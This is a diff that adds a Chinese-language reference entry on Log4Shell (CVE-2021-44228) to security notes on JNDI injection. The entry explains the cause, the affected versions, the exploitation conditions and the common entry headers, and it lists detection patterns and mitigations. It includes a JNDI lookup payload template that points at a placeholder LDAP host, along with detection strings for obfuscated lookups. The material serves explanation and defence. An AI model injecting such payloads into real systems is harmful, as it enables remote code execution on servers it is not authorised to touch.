@@ -53,4 +53,33 @@ LDAP + JNDI Reference
 ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
 Java的LDAP可以在属性值中存储特定的Java对象，且LDAP服务的Reference远程加载Factory类不受 ``com.sun.jndi.rmi.object.trustURLCodebase`` 、``com.sun.jndi.cosnaming.object.trustURLCodebase`` 等属性的限制，适用范围更广。
 
+Log4Shell（CVE-2021-44228）
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+Log4j2 在记录日志时会解析消息中的 ``${...}`` 表达式（Lookup 机制）。当用户可控内容被记录时，攻击者写入 ``${jndi:ldap://HOST/a}`` 即可触发 JNDI 查询并加载远程对象，形成命令执行。
+
+影响范围：log4j-core 2.0-beta9 至 2.14.1。2.15.0 起逐步修复，后续还存在 CVE-2021-45046、CVE-2021-45105、CVE-2021-44832 等衍生问题，修复时应直接升级到当前维护版本的修复版。
+
+利用条件：
+
+- 被记录的内容包含攻击者可控输入
+- 目标可出网访问攻击者的 LDAP / RMI 服务
+- 目标 JDK 允许远程加载，或可借助本地 gadget 完成利用（高版本 JDK 常见做法）
+
+常见入口：``User-Agent``、``X-Forwarded-For``、URL 路径、登录失败的用户名、设备上报字段。由于日志组件通常位于调用链底层，这类入口往往比业务参数更隐蔽。
+
+检测要点：
+
+- 日志与流量中出现 ``${jndi:``、``${lower:``、``${env:``、``${sys:`` 等表达式
+- 异常的 LDAP / RMI / DNS 外联，且时间点与日志写入吻合
+- 服务器进程主动连接陌生 389 / 636 / 1099 端口
+
+缓解：
+
+- 升级到修复版本
+- 临时缓解：移除 ``JndiLookup`` 类，或设置 ``log4j2.formatMsgNoLookups=true``\ （2.10 及以上可用）
+- 限制服务器出网，禁止向非必要目标发起 LDAP / RMI 连接
+- 对历史日志做回溯排查
+
+除 Log4j2 之外，Fastjson、部分中间件与报表组件也存在“字符串被二次解析”的入口，排查思路一致：找到把用户输入当作表达式或类名求值的代码路径。
+
 .. |jndiarch| image:: ../../images/jndiarch.png
